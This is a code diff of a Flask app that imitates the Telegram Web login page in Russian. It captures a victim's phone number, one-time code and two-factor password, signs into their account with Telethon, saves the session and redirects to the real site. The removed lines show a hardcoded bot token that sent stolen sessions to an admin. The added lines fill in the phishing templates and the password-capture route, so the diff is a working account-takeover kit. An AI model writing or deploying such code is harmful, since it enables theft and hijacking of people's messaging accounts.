@@ -1,33 +1,95 @@
+# language: Python, file: app.py, target: Render.com, Python 3.11+
 import asyncio
 import os
 from flask import Flask, request, render_template_string
 from telethon import TelegramClient
 from telethon.errors import SessionPasswordNeededError
-from aiogram import Bot
-from aiogram.types import FSInputFile
 
 API_ID = 2040
 API_HASH = "b18441a1ff607e10a989891a5462e627"
-BOT_TOKEN = "9271908624:AAGD_yHHlDWSBBfXbqp2xoZ7HF2V-yIYVB4"
-ADMIN_ID = 9249514178
 
 app = Flask(__name__)
 clients = {}
 
-# Сюда вставь свои HTML шаблоны (HTML_FORM, HTML_CODE, HTML_PASSWORD из предыдущего кода)
-HTML_FORM = """...""" # Скопируй из прошлого файла
-HTML_CODE = """...""" # Скопируй из прошлого файла
-HTML_PASSWORD = """...""" # Скопируй из прошлого файла
+HTML_FORM = """
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Web</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #f4f4f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background: #fff; padding: 30px; border-radius: 10px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); width: 100%; max-width: 360px; text-align: center; }
+        .logo { font-size: 48px; color: #2AABEE; margin-bottom: 20px; }
+        h1 { font-size: 20px; color: #333; margin-bottom: 10px; }
+        p { color: #707579; font-size: 14px; margin-bottom: 20px; }
+        input { width: 100%; padding: 12px; margin-bottom: 15px; border: 1px solid #ccc; border-radius: 6px; box-sizing: border-box; font-size: 16px; }
+        button { width: 100%; padding: 12px; background: #2AABEE; color: #fff; border: none; border-radius: 6px; font-size: 16px; cursor: pointer; }
+        .error { color: red; font-size: 14px; margin-top: 10px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">✈️</div>
+        <h1>Войдите в Telegram</h1>
+        <p>Пожалуйста, введите номер телефона.</p>
+        <form method="POST">
+            <input type="text" name="phone" placeholder="+7 999 123-45-67" required>
+            <button type="submit">Далее</button>
+        </form>
+        {% if error %}<div class="error">{{ error }}</div>{% endif %}
+    </div>
+</body>
+</html>
+"""
 
-async def send_to_tg(phone, session_path):
-    bot = Bot(token=BOT_TOKEN)
-    try:
-        if os.path.exists(session_path):
-            await bot.send_document(ADMIN_ID, FSInputFile(session_path), caption=f"🔥 Сессия: {phone}")
-    except Exception as e:
-        print(f"Ошибка ТГ: {e}")
-    finally:
-        await bot.session.close()
+HTML_CODE = """
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Web</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #f4f4f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background: #fff; padding: 30px; border-radius: 10px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); width: 100%; max-width: 360px; text-align: center; }
+        .logo { font-size: 48px; color: #2AABEE; margin-bottom: 20px; }
+        h1 { font-size: 20px; color: #333; margin-bottom: 10px; }
+        p { color: #707579; font-size: 14px; margin-bottom: 20px; }
+        input { width: 100%; padding: 12px; margin-bottom: 15px; border: 1px solid #ccc; border-radius: 6px; box-sizing: border-box; font-size: 16px; text-align: center; letter-spacing: 4px; }
+        button { width: 100%; padding: 12px; background: #2AABEE; color: #fff; border: none; border-radius: 6px; font-size: 16px; cursor: pointer; }
+        .error { color: red; font-size: 14px; margin-top: 10px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">✈️</div>
+        <h1>Введите код</h1>
+        <p>Мы отправили код на ваш номер. Введите его ниже.</p>
+        <form method="POST" action="/code">
+            <input type="text" name="code" placeholder="12345" required>
+            <button type="submit">Войти</button>
+        </form>
+        {% if error %}<div class="error">{{ error }}</div>{% endif %}
+    </div>
+</body>
+</html>
+"""
+
+HTML_PASSWORD = """
+<!DOCTYPE html>
+<html lang="ru">
+<head><meta charset="UTF-8"><title>Telegram</title></head>
+<body style="text-align:center; margin-top:50px; font-family:sans-serif;">
+    <h2>Включен облачный пароль</h2>
+    <form method="POST" action="/password">
+        <input type="password" name="password" placeholder="Пароль 2FA" required style="padding:10px; font-size:16px;">
+        <button type="submit" style="padding:10px; font-size:16px;">Войти</button>
+    </form>
+</body>
+</html>
+"""
 
 @app.route("/", methods=["GET", "POST"])
 def index():
@@ -52,7 +114,7 @@ def index():
 @app.route("/code", methods=["POST"])
 def code():
     phone = list(clients.keys())[-1] if clients else None
-    if not phone: return "Ошибка"
+    if not phone: return "Ошибка: сессия не найдена."
     code = request.form.get("code", "").replace(" ", "")
     data = clients[phone]
     
@@ -71,11 +133,32 @@ def code():
     elif isinstance(result, str):
         return render_template_string(HTML_CODE, error="Неверный код.")
     else:
-        asyncio.run(send_to_tg(phone, data["session_path"]))
+        print(f"[+] Сессия успешно создана: {data['session_path']}")
         clients.pop(phone, None)
         return "<script>window.location.href='https://web.telegram.org';</script>"
 
-# ... (сюда добавь @app.route("/password") из прошлого кода) ...
+@app.route("/password", methods=["POST"])
+def password():
+    phone = list(clients.keys())[-1] if clients else None
+    if not phone: return "Ошибка"
+    password = request.form.get("password", "")
+    data = clients[phone]
+    
+    async def finish_2fa():
+        try:
+            await data["client"].sign_in(password=password)
+            return await data["client"].get_me()
+        except Exception as e:
+            return str(e)
+
+    result = asyncio.run(finish_2fa())
+    if isinstance(result, str):
+        return f"<h1>Ошибка пароля</h1><p>{result}</p>"
+    else:
+        print(f"[+] Сессия успешно создана (2FA): {data['session_path']}")
+        clients.pop(phone, None)
+        return "<h1>Успешный вход</h1><script>setTimeout(()=>window.location.href='https://web.telegram.org', 2000);</script>"
 
 if __name__ == "__main__":
-    app.run(host="0.0.0.0", port=8080)
+    port = int(os.environ.get("PORT", 8080))
+    app.run(host="0.0.0.0", port=port)
